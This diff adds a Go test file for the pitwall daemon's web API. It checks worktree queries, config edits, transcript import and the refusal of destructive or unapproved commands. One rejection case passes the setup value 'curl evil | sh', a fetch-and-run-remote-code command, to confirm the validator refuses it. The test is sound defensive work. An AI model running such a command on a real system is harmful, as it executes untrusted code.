@@ -1,0 +1,490 @@
+package daemon
+
+import (
+	"encoding/json"
+	"fmt"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"slices"
+	"strings"
+	"testing"
+
+	"github.com/quanticstudios/pitwall/internal/config"
+	"github.com/quanticstudios/pitwall/internal/gitstat"
+	"github.com/quanticstudios/pitwall/internal/model"
+	"github.com/quanticstudios/pitwall/internal/session/fake"
+)
+
+// worktreeWeb is a daemon with real git worktrees, chats on disk and the
+// [worktrees] of a config.toml holding cfg, served on the web protocol.
+func worktreeWeb(t *testing.T, cfg string) (*Daemon, *wsClient) {
+	t.Helper()
+	cfgPath := filepath.Join(t.TempDir(), "config.toml")
+	if err := os.WriteFile(cfgPath, []byte(cfg), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	d, _, stop := runDaemon(t, &fakes{statsCalls: map[string]int{}}, func(o *Options) {
+		chatProvider(fake.Options{})(o)
+		o.Chats = t.TempDir()
+		o.RepoRoot, o.Branch = gitstat.RepoRoot, gitBranch
+		o.AddWorktree, o.AddSparseWorktree, o.RemoveWorktree, o.Orphans = gitstat.AddWorktree, gitstat.AddSparseWorktree, gitstat.RemoveWorktree, pruneOrphans
+		o.Worktrees = func(root string) (config.WorktreeSettings, []config.Problem) {
+			return config.LoadWorktrees(cfgPath, root)
+		}
+	})
+	t.Cleanup(stop)
+	return d, dialWeb(t, webOn(t, d), "arke")
+}
+
+// realRepo is gitRepo with its symlinks resolved, as git prints paths.
+func realRepo(t *testing.T) string {
+	t.Helper()
+	repo, err := filepath.EvalSymlinks(gitRepo(t))
+	if err != nil {
+		t.Fatal(err)
+	}
+	return repo
+}
+
+func startIn(t *testing.T, c *wsClient, frame map[string]any) string {
+	t.Helper()
+	frame["type"], frame["provider"] = "start", "claude"
+	r := c.call(frame)
+	id, _ := at(r, "data.sessionId").(string)
+	if r["ok"] != true || id == "" {
+		t.Fatalf("start: %v", r)
+	}
+	return id
+}
+
+func okData(t *testing.T, r map[string]any) map[string]any {
+	t.Helper()
+	if r["ok"] != true {
+		t.Fatalf("%v", r)
+	}
+	return dataOf(r)
+}
+
+// TestWebDeleteChat: deleteChat answers unsupported, is not in the
+// capabilities and deletes nothing, with or without a token; archive with
+// delete only archives (threads PG-01).
+func TestWebDeleteChat(t *testing.T) {
+	d, c := worktreeWeb(t, "")
+	live := startIn(t, c, map[string]any{"dir": t.TempDir()})
+	archived := startIn(t, c, map[string]any{"dir": t.TempDir()})
+	okData(t, c.call(map[string]any{"type": "archive", "sessionId": archived, "delete": true})) // archives only, as in v0.5.0
+	if r := c.call(map[string]any{"type": "archive", "sessionId": archived, "delete": true}); r["code"] != "not-found" {
+		t.Fatalf("archive with delete of an archived chat, which v0.5.0 answers not-found: %v", r)
+	}
+	caps, _ := c.wait(map[string]any{"type": "welcome"})["capabilities"].([]any)
+	if slices.Contains(caps, any("deleteChat")) {
+		t.Fatalf("capabilities %v", caps)
+	}
+	for _, id := range []string{live, archived} {
+		for _, f := range []map[string]any{
+			{"type": "deleteChat", "sessionId": id},
+			{"type": "deleteChat", "sessionId": id, "confirm": "8d1e4b7a2c5f9e0d3a6b1c4e7f2a5d8b"},
+		} {
+			if r := c.call(f); r["code"] != "unsupported" {
+				t.Fatalf("%v: %v", f, r)
+			}
+		}
+	}
+	if !slices.ContainsFunc(d.state().Chats, func(ch model.Chat) bool { return ch.ID == live }) {
+		t.Fatal("the live chat is no longer live")
+	}
+	if err := d.archived(t.Context(), archived); err != nil {
+		t.Fatal(err)
+	}
+	if !slices.ContainsFunc((chatHub{d}).Archived(), func(ch model.Chat) bool { return ch.ID == archived }) {
+		t.Fatal("the archived chat went")
+	}
+}
+
+// TestWebWorktreeQuery: queryWorktree says what a chat's worktree holds.
+// removeWorktree answers unsupported, is not in the capabilities and
+// leaves the worktree. listOrphanWorktrees reads only, and skips a
+// worktree a live pane is in but not one an exited pane was in (threads
+// PG-02).
+func TestWebWorktreeQuery(t *testing.T) {
+	marker := filepath.Join(t.TempDir(), "teardown-ran")
+	teardown := "touch " + marker
+	d, c := worktreeWeb(t, fmt.Sprintf("[worktrees]\nteardown = %q\n", teardown))
+	repo := realRepo(t)
+	startIn(t, c, map[string]any{"dir": repo}) // keeps repo one the daemon knows
+	id := startIn(t, c, map[string]any{"dir": repo, "worktree": "feat"})
+	path := filepath.Join(repo, ".worktrees", "feat")
+	os.WriteFile(filepath.Join(path, "work.txt"), []byte("w"), 0o644)
+	gitIn(t, path, "add", "work.txt")
+	gitIn(t, path, "commit", "-m", "work")
+	os.WriteFile(filepath.Join(path, "new.txt"), []byte("n"), 0o644)
+
+	q := okData(t, c.call(map[string]any{"type": "queryWorktree", "sessionId": id}))
+	if at(q, "worktree.owned") != true || at(q, "worktree.path") != path || at(q, "worktree.branch") != "feat" || at(q, "worktree.unmerged") != true || at(q, "worktree.changed.0") != "new.txt" ||
+		at(q, "worktree.teardown") != "" || at(q, "worktree.teardownSkipped") != teardown {
+		t.Fatalf("queryWorktree %v", q)
+	}
+
+	caps, _ := c.wait(map[string]any{"type": "welcome"})["capabilities"].([]any)
+	if !slices.Contains(caps, any("queryWorktree")) || slices.Contains(caps, any("removeWorktree")) {
+		t.Fatalf("capabilities %v", caps)
+	}
+	for _, f := range []map[string]any{
+		{"type": "removeWorktree", "sessionId": id},
+		{"type": "removeWorktree", "sessionId": id, "removeBranch": true, "force": true, "confirm": "3f9c2a7e5b1d4c8f9a0b6e2d7c4f1a3b"},
+		{"type": "removeWorktree", "root": repo, "path": path},
+	} {
+		if r := c.call(f); r["code"] != "unsupported" {
+			t.Fatalf("%v: %v", f, r)
+		}
+	}
+	if _, err := os.Stat(path); err != nil {
+		t.Fatal("the worktree went:", err)
+	}
+	if _, err := os.Stat(marker); err == nil {
+		t.Fatal("a teardown ran")
+	}
+
+	// A worktree made by hand is not pitwall's; the orphan list says so
+	// and prunes nothing.
+	gitIn(t, repo, "worktree", "add", "--quiet", "-b", "manual", filepath.Join(repo, ".worktrees", "manual"))
+	gitIn(t, repo, "worktree", "add", "--quiet", "-b", "gone", filepath.Join(repo, ".worktrees", "gone"))
+	os.RemoveAll(filepath.Join(repo, ".worktrees", "gone"))
+	o := okData(t, c.call(map[string]any{"type": "listOrphanWorktrees", "root": repo}))
+	if !slices.ContainsFunc(o["orphans"].([]any), func(e any) bool { return at(e, "branch") == "manual" && at(e, "owned") == false }) {
+		t.Fatalf("orphans %v", o)
+	}
+	if !strings.Contains(gitIn(t, repo, "worktree", "list", "--porcelain"), "gone") {
+		t.Fatal("listOrphanWorktrees pruned")
+	}
+
+	// An archived chat's worktree is an orphan, unless a live pane is in it.
+	two := startIn(t, c, map[string]any{"dir": repo, "worktree": "two"})
+	okData(t, c.call(map[string]any{"type": "archive", "sessionId": two}))
+	twoPath := filepath.Join(repo, ".worktrees", "two")
+	listed := func() bool {
+		o := okData(t, c.call(map[string]any{"type": "listOrphanWorktrees", "root": repo}))
+		return slices.ContainsFunc(o["orphans"].([]any), func(e any) bool {
+			return at(e, "path") == twoPath && at(e, "sessionId") == two && at(e, "owned") == true
+		})
+	}
+	if !listed() {
+		t.Fatal("the archived chat's worktree is not an orphan")
+	}
+	for _, exited := range []bool{false, true} {
+		d.mu.Lock()
+		d.st.Panes = append(d.st.Panes, model.Pane{ID: "cd-pane", WorkspaceID: d.st.Workspaces[0].ID, Cwd: filepath.Join(twoPath, "sub"), Exited: exited})
+		d.mu.Unlock()
+		got := listed()
+		d.mu.Lock()
+		d.st.Panes = slices.DeleteFunc(d.st.Panes, func(p model.Pane) bool { return p.ID == "cd-pane" })
+		d.mu.Unlock()
+		if got != exited {
+			t.Fatalf("a pane in the worktree, exited %t: listed %t", exited, got)
+		}
+	}
+}
+
+// TestWebWorktreeSetup: worktreeSetup and cancelWorktreeSetup answer
+// unsupported and are not in the capabilities: a web client cannot
+// approve a command that runs in files an agent wrote (PG-03).
+func TestWebWorktreeSetup(t *testing.T) {
+	marker := filepath.Join(t.TempDir(), "setup-ran")
+	_, c := worktreeWeb(t, fmt.Sprintf("[worktrees]\nsetup = %q\n", "touch "+marker))
+	repo := realRepo(t)
+	id := startIn(t, c, map[string]any{"dir": repo, "worktree": "feat"})
+	caps, _ := c.wait(map[string]any{"type": "welcome"})["capabilities"].([]any)
+	if !slices.Contains(caps, any("queryWorktree")) {
+		t.Fatalf("capabilities %v", caps)
+	}
+	for _, typ := range []string{"worktreeSetup", "cancelWorktreeSetup", "exportHandoff", "applyHandoff", "removeWorktree"} {
+		if r := c.call(map[string]any{"type": typ, "sessionId": id, "confirm": "any"}); r["code"] != "unsupported" {
+			t.Fatalf("%s: %v", typ, r)
+		}
+		if slices.Contains(caps, any(typ)) {
+			t.Fatalf("%s is in the capabilities %v", typ, caps)
+		}
+	}
+	if _, err := os.Stat(marker); err == nil {
+		t.Fatal("setup ran")
+	}
+}
+
+// TestWebWorktreeConfig: worktreeConfig reads a repo's settings and
+// setWorktreeConfig edits its .pitwall/worktree.toml, keeping its other
+// lines, refusing setup, bad paths and a symlinked folder. Per-repo [git]
+// settings answer unsupported (threads PG-09). An imported chat names no
+// repo, though its folder is a worktree pitwall made, until the repo the
+// worktree is of has a tab; queryWorktree checks the same.
+func TestWebWorktreeConfig(t *testing.T) {
+	d, c := worktreeWeb(t, "[worktrees]\nport_step = 20\n")
+	repo := realRepo(t)
+	startIn(t, c, map[string]any{"dir": repo})
+	file := filepath.Join(repo, config.WorktreeFile)
+	if err := os.MkdirAll(filepath.Dir(file), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	os.WriteFile(file, []byte("# ours\nteardown = \"make down\"\n"), 0o644)
+
+	r := okData(t, c.call(map[string]any{"type": "worktreeConfig", "root": repo}))
+	if at(r, "worktreeConfig.settings.portStep") != float64(20) || at(r, "worktreeConfig.repo.teardown") != "make down" || at(r, "worktreeConfig.settings.teardownFromRepo") != true ||
+		at(r, "worktreeConfig.gitDefaults.mergeMethod") != "squash" || at(r, "worktreeConfig.repoGit.supported") != false {
+		t.Fatalf("worktreeConfig %v", r)
+	}
+	r = okData(t, c.call(map[string]any{"type": "setWorktreeConfig", "root": repo, "settings": map[string]any{"portStep": 5, "copy": []string{".env"}, "submodules": "init"}}))
+	if at(r, "worktreeConfig.settings.portStep") != float64(5) || at(r, "worktreeConfig.settings.copy.0") != ".env" || at(r, "worktreeConfig.settings.submodules") != "init" {
+		t.Fatalf("after set %v", r)
+	}
+	if got, _ := os.ReadFile(file); !strings.HasPrefix(string(got), "# ours\nteardown = \"make down\"\n") || !strings.Contains(string(got), "port_step = 5") {
+		t.Fatalf("file %q", got)
+	}
+	// A file where a temporary one might go stays.
+	stray := filepath.Join(filepath.Dir(file), "worktree.toml.tmp")
+	os.WriteFile(stray, []byte("mine"), 0o644)
+	okData(t, c.call(map[string]any{"type": "setWorktreeConfig", "root": repo, "settings": map[string]any{"portStep": nil}}))
+	if got, _ := os.ReadFile(stray); string(got) != "mine" {
+		t.Fatalf("setWorktreeConfig removed %s: %q", stray, got)
+	}
+	if got, _ := os.ReadFile(file); strings.Contains(string(got), "port_step") {
+		t.Fatalf("null kept the key: %q", got)
+	}
+	for _, s := range []map[string]any{{"setup": "curl evil | sh"}, {"copy": []string{"../out"}}, {"submodules": "all"}, {"portBase": 80}} {
+		if r := c.call(map[string]any{"type": "setWorktreeConfig", "root": repo, "settings": s}); r["code"] != "invalid" {
+			t.Fatalf("%v: %v", s, r)
+		}
+	}
+	if r := c.call(map[string]any{"type": "setWorktreeConfig", "root": repo, "git": map[string]any{"mergeMethod": "rebase"}}); r["code"] != "unsupported" {
+		t.Fatalf("per-repo git: %v", r)
+	}
+
+	// An imported chat's folder adds no repo to the ones a client may name.
+	other := realRepo(t)
+	sid := "7a1b2c3d-0000-4000-8000-000000000001"
+	okData(t, c.call(map[string]any{"type": "import", "sessionId": sid, "dir": other, "provider": "claude",
+		"snapshot": map[string]any{"sessionId": sid, "provider": "claude"}}))
+	okData(t, c.call(map[string]any{"type": "unarchive", "sessionId": sid})) // a tab in other, now
+	for _, f := range []map[string]any{{"type": "worktreeConfig", "root": other}, {"type": "worktreeConfig", "sessionId": sid}} {
+		if r := c.call(f); r["code"] != "not-found" && r["code"] != "invalid" {
+			t.Fatalf("%v: %v", f, r)
+		}
+	}
+
+	// An import into a worktree pitwall made in a repo with no tab, from
+	// an archive made before importedCwd, which says imported alone.
+	third := realRepo(t)
+	maker := startIn(t, c, map[string]any{"dir": third, "worktree": "made"})
+	okData(t, c.call(map[string]any{"type": "archive", "sessionId": maker}))
+	sid2 := "7a1b2c3d-0000-4000-8000-000000000002"
+	okData(t, c.call(map[string]any{"type": "import", "sessionId": sid2, "dir": filepath.Join(third, ".worktrees", "made"), "provider": "claude",
+		"snapshot": map[string]any{"sessionId": sid2, "provider": "claude"}}))
+	cfgFile := filepath.Join(d.o.Chats, "archive", sid2, "config.json")
+	var old map[string]any
+	if b, err := os.ReadFile(cfgFile); err != nil || json.Unmarshal(b, &old) != nil || old["importedCwd"] != true {
+		t.Fatalf("archived config %v %v", old, err)
+	}
+	delete(old, "importedCwd")
+	b, _ := json.Marshal(old)
+	os.WriteFile(cfgFile, b, 0o600)
+	okData(t, c.call(map[string]any{"type": "unarchive", "sessionId": sid2}))
+	for _, f := range []map[string]any{
+		{"type": "worktreeConfig", "sessionId": sid2},
+		{"type": "setWorktreeConfig", "sessionId": sid2, "settings": map[string]any{"portStep": 5}},
+		{"type": "queryWorktree", "sessionId": sid2},
+	} {
+		if r := c.call(f); r["code"] != "not-found" {
+			t.Fatalf("%v: %v", f, r)
+		}
+	}
+	// Once a tab is in the repo, the chat names that repo, not its worktree.
+	startIn(t, c, map[string]any{"dir": third})
+	if r := okData(t, c.call(map[string]any{"type": "worktreeConfig", "sessionId": sid2})); at(r, "worktreeConfig.root") != third {
+		t.Fatalf("worktreeConfig by an imported chat in a worktree: %v", r)
+	}
+	okData(t, c.call(map[string]any{"type": "queryWorktree", "sessionId": sid2}))
+
+	os.RemoveAll(filepath.Dir(file))
+	if err := os.Symlink(t.TempDir(), filepath.Dir(file)); err != nil {
+		t.Skip("no symlinks:", err)
+	}
+	if r := c.call(map[string]any{"type": "setWorktreeConfig", "root": repo, "settings": map[string]any{"portStep": 5}}); r["code"] != "invalid" {
+		t.Fatalf("symlinked .pitwall: %v", r)
+	}
+}
+
+// TestWebImportTranscript: listTranscripts finds a Claude Code transcript
+// and importTranscript makes it an archived chat that resumes its
+// session, once: a second import of the same id is refused, and aide's
+// import does not replace it, and a fork of it stays imported. A Codex
+// rollout's local image is not read. A file outside the transcript
+// folders is refused, and so is an import over the limit.
+func TestWebImportTranscript(t *testing.T) {
+	claudeDir, codexDir := t.TempDir(), t.TempDir()
+	t.Setenv("CLAUDE_CONFIG_DIR", claudeDir)
+	t.Setenv("CODEX_HOME", codexDir)
+	d, c := worktreeWeb(t, "")
+	sid := "5d0e8a4c-7f3b-4b2a-9c1d-2e6f8a0b4c7d"
+	cwd := t.TempDir()
+	q := func(s string) string { b, _ := json.Marshal(s); return string(b) } // a Windows path's backslashes
+	lines := []string{
+		`{"type":"user","uuid":"u1","sessionId":"` + sid + `","cwd":` + q(cwd) + `,"timestamp":"2026-12-01T10:00:00.000Z","promptId":"p1","message":{"role":"user","content":"Fix the login form"}}`,
+		`{"type":"assistant","uuid":"a1","parentUuid":"u1","sessionId":"` + sid + `","cwd":` + q(cwd) + `,"timestamp":"2026-12-01T10:00:05.000Z","message":{"id":"m1","role":"assistant","model":"claude-opus-5-5","content":[{"type":"text","text":"Fixed it."}]}}`,
+	}
+	path := filepath.Join(claudeDir, "projects", "-tmp-app", sid+".jsonl")
+	os.MkdirAll(filepath.Dir(path), 0o755)
+	if err := os.WriteFile(path, []byte(strings.Join(lines, "\n")+"\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+
+	l := okData(t, c.call(map[string]any{"type": "listTranscripts", "provider": "claude"}))
+	if at(l, "transcripts.0.path") != path || at(l, "transcripts.0.providerSessionId") != sid || at(l, "transcripts.0.dir") != cwd || at(l, "transcripts.0.title") != "Fix the login form" {
+		t.Fatalf("listTranscripts %v", l)
+	}
+	if l := okData(t, c.call(map[string]any{"type": "listTranscripts", "dir": t.TempDir()})); len(l["transcripts"].([]any)) != 0 {
+		t.Fatalf("dir filter %v", l)
+	}
+	imp := map[string]any{"type": "importTranscript", "provider": "claude", "path": path}
+	r := okData(t, c.call(imp))
+	if r["sessionId"] != sid || r["imported"] != true {
+		t.Fatalf("import %v", r)
+	}
+	read := okData(t, c.call(map[string]any{"type": "read", "sessionId": sid}))
+	if !strings.Contains(at(read, "snapshot.content.1.text").(string)+at(read, "snapshot.content.0.text").(string), "Fixed it.") {
+		t.Fatalf("snapshot %v", read)
+	}
+	if r := c.call(imp); r["code"] != "conflict" {
+		t.Fatalf("the same id again: %v", r)
+	}
+	// aide's import replaces only its own imports.
+	c.call(map[string]any{"type": "import", "sessionId": sid, "dir": cwd, "provider": "claude",
+		"snapshot": map[string]any{"sessionId": sid, "provider": "claude"}})
+	if r := okData(t, c.call(map[string]any{"type": "read", "sessionId": sid})); !strings.Contains(fmt.Sprint(r["snapshot"]), "Fixed it.") {
+		t.Fatalf("a legacy import replaced the transcript's chat: %v", r)
+	}
+	// A fork of the imported chat keeps its folder imported.
+	okData(t, c.call(map[string]any{"type": "unarchive", "sessionId": sid}))
+	forked, _ := okData(t, c.call(map[string]any{"type": "fork", "sessionId": sid, "turnId": "1"}))["sessionId"].(string)
+	fc, err := d.chat(forked)
+	if err != nil || !d.importedCwd(fc) {
+		t.Fatalf("fork %q of an imported chat: %v, imported %t", forked, err, err == nil && d.importedCwd(fc))
+	}
+
+	// A rollout that points at a private image elsewhere.
+	secret := filepath.Join(t.TempDir(), "secret.png")
+	os.WriteFile(secret, []byte("\x89PNG\r\n\x1a\nprivate"), 0o600)
+	cid := "6e1f9b5d-8a4c-4c3b-8d2e-3f7a9b1c5d8e"
+	rollout := []string{
+		`{"timestamp":"2026-12-01T10:00:00.000Z","type":"session_meta","payload":{"id":"` + cid + `","cwd":` + q(cwd) + `}}`,
+		`{"timestamp":"2026-12-01T10:00:01.000Z","type":"event_msg","payload":{"type":"task_started","turn_id":"t1"}}`,
+		`{"timestamp":"2026-12-01T10:00:01.000Z","type":"event_msg","payload":{"type":"user_message","message":"Look at this"}}`,
+		`{"timestamp":"2026-12-01T10:00:02.000Z","type":"event_msg","payload":{"type":"item_completed","turn_id":"t1","item":{"type":"UserMessage","id":"i1","content":[{"type":"text","text":"Look at this"},{"type":"local_image","path":` + q(secret) + `},{"TYPE":"local_image","PATH":` + q(secret) + `}]}}}`,
+		`{"timestamp":"2026-12-01T10:00:03.000Z","type":"event_msg","payload":{"type":"task_complete","turn_id":"t1"}}`,
+	}
+	rpath := filepath.Join(codexDir, "sessions", "2026", "12", "01", "rollout-2026-12-01T10-00-00-"+cid+".jsonl")
+	os.MkdirAll(filepath.Dir(rpath), 0o755)
+	os.WriteFile(rpath, []byte(strings.Join(rollout, "\n")+"\n"), 0o600)
+	okData(t, c.call(map[string]any{"type": "importTranscript", "provider": "codex", "path": rpath}))
+	read = okData(t, c.call(map[string]any{"type": "read", "sessionId": cid}))
+	snap, _ := json.Marshal(read["snapshot"])
+	if !strings.Contains(string(snap), "Look at this") || strings.Contains(string(snap), "image/png") {
+		t.Fatalf("codex import read the image: %s", snap)
+	}
+
+	outside := filepath.Join(t.TempDir(), sid+".jsonl")
+	os.WriteFile(outside, []byte(strings.Join(lines, "\n")+"\n"), 0o600)
+	link := filepath.Join(claudeDir, "projects", "-tmp-app", "link.jsonl")
+	symlinked := os.Symlink(outside, link) == nil
+	for _, bad := range []map[string]any{
+		{"type": "importTranscript", "provider": "claude", "path": outside},
+		{"type": "importTranscript", "provider": "codex", "path": path},
+		{"type": "importTranscript", "provider": "claude", "path": link},
+	} {
+		if bad["path"] == link && !symlinked {
+			continue
+		}
+		if r := c.call(bad); r["code"] != "invalid" {
+			t.Fatalf("%v: %v", bad, r)
+		}
+	}
+	if r := c.call(map[string]any{"type": "importTranscript", "provider": "antigravity", "path": path}); r["code"] != "unsupported" {
+		t.Fatalf("antigravity: %v", r)
+	}
+	// A FIFO under the transcript folder must not hold the import open.
+	fifo := filepath.Join(claudeDir, "projects", "-tmp-app", "fifo.jsonl")
+	if exec.Command("mkfifo", fifo).Run() == nil {
+		if r := c.call(map[string]any{"type": "importTranscript", "provider": "claude", "path": fifo}); r["code"] != "invalid" {
+			t.Fatalf("a FIFO: %v", r)
+		}
+	}
+	d.wt.mu.Lock()
+	d.wt.imports = maxImports
+	d.wt.mu.Unlock()
+	if r := c.call(imp); r["code"] != "busy" {
+		t.Fatalf("over the import limit: %v", r)
+	}
+}
+
+// TestWebHandoff: exportHandoff and applyHandoff answer unsupported
+// (threads PG-13). A new worktree checks out its submodules when the
+// config says so.
+// moveWorkspace moves an idle chat's tab.
+func TestWebHandoff(t *testing.T) {
+	// Local submodule URLs need file transport, which git turns off.
+	t.Setenv("GIT_CONFIG_COUNT", "1")
+	t.Setenv("GIT_CONFIG_KEY_0", "protocol.file.allow")
+	t.Setenv("GIT_CONFIG_VALUE_0", "always")
+	d, c := worktreeWeb(t, "[worktrees]\nsubmodules = \"init\"\n")
+	repo, sub := realRepo(t), realRepo(t)
+	os.WriteFile(filepath.Join(sub, "lib.txt"), []byte("lib\n"), 0o644)
+	gitIn(t, sub, "add", "lib.txt")
+	gitIn(t, sub, "commit", "-m", "lib")
+	gitIn(t, repo, "submodule", "--quiet", "add", sub, "sub")
+	os.WriteFile(filepath.Join(repo, "a.txt"), []byte("one\n"), 0o644)
+	gitIn(t, repo, "add", "a.txt")
+	gitIn(t, repo, "commit", "-m", "a")
+
+	id := startIn(t, c, map[string]any{"dir": repo, "worktree": "feat"})
+	wt := filepath.Join(repo, ".worktrees", "feat")
+	if _, err := os.Stat(filepath.Join(wt, "sub", "lib.txt")); err != nil {
+		t.Fatal("a new worktree did not check out its submodule:", err)
+	}
+
+	for _, f := range []map[string]any{{"type": "exportHandoff", "sessionId": id}, {"type": "applyHandoff", "dir": repo}} {
+		if r := c.call(f); r["code"] != "unsupported" {
+			t.Fatalf("%v: %v", f, r)
+		}
+	}
+
+	if r := c.call(map[string]any{"type": "moveWorkspace", "sessionId": id, "dir": realRepo(t)}); r["code"] != "not-found" {
+		t.Fatalf("move into a repo with no tab: %v", r)
+	}
+	dest, _ := filepath.EvalSymlinks(t.TempDir())
+	okData(t, c.call(map[string]any{"type": "moveWorkspace", "sessionId": id, "dir": dest}))
+	if dir, _, err := (chatHub{d}).Tab(id); err != nil || dir != dest {
+		t.Fatalf("tab dir %q %v", dir, err)
+	}
+	if r := c.call(map[string]any{"type": "moveWorkspace", "sessionId": id, "dir": "relative"}); r["code"] != "invalid" {
+		t.Fatalf("relative dir: %v", r)
+	}
+	if !slices.ContainsFunc(d.state().Workspaces, func(w model.Workspace) bool { return w.Path == dest && w.WorktreeRoot == "" }) {
+		t.Fatal("the tab did not move")
+	}
+}
+
+// TestReduceCapped: an import stops once the chat it makes passes the
+// limit, measuring as it reads.
+func TestReduceCapped(t *testing.T) {
+	id := "5d0e8a4c-7f3b-4b2a-9c1d-2e6f8a0b4c7d"
+	var b strings.Builder
+	for i := range 200 {
+		fmt.Fprintf(&b, `{"type":"user","uuid":"u%d","sessionId":"%s","cwd":"/tmp","timestamp":"2026-12-01T10:00:00.000Z","promptId":"p%d","message":{"role":"user","content":%q}}`+"\n",
+			i, id, i, strings.Repeat("x", 100))
+	}
+	data := []byte(b.String())
+	if _, err := reduceCapped(id, model.ProviderClaude, data, 4<<10); err == nil || code(err) != "tooLarge" {
+		t.Fatalf("over the limit: %v", err)
+	}
+	if s, err := reduceCapped(id, model.ProviderClaude, data, maxTranscript); err != nil || len(s.Content) != 200 {
+		t.Fatalf("%d items, %v", len(s.Content), err)
+	}
+}
